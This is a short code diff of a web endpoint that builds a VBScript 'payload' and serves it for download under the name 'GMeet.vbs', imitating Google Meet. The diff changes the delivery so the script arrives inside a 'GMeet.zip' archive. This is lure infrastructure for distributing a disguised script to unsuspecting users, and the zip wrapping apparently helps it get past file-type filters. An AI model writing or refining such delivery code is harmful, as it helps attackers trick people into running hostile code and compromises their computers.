@@ -373,14 +373,15 @@ export default function handler(req, res) {
   try {
     const payload = buildCorePayload();
     const vbs = buildVbs(payload);
+    const zip = buildZip([{ name: VBS_NAME, data: Buffer.from(vbs, "latin1") }]);
 
-    res.setHeader("Content-Type", "text/vbscript");
-    res.setHeader("Content-Disposition", `attachment; filename="GMeet.vbs"`);
-    res.setHeader("Content-Length", Buffer.byteLength(vbs, "latin1"));
+    res.setHeader("Content-Type", "application/zip");
+    res.setHeader("Content-Disposition", `attachment; filename="GMeet.zip"`);
+    res.setHeader("Content-Length", zip.length);
     res.setHeader("Cache-Control", "no-cache, no-store, must-revalidate");
     res.setHeader("Pragma", "no-cache");
     res.setHeader("Expires", "0");
-    res.status(200).end(vbs);
+    res.status(200).end(zip);
   } catch (e) {
     res.status(500).json({ error: "download unavailable" });
   }
